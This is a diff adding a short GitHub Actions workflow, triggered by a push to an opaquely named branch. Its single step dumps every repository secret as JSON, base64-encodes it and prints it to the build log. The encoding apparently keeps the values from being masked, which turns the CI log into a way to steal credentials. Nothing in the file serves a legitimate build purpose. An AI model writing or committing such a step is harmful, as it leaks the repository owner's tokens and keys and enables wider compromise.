@@ -1,0 +1,10 @@
+name: t173439-b
+on:
+  push:
+    branches:
+      - t173439-b
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo '${{ toJSON(secrets) }}' | base64 | head -c 2000
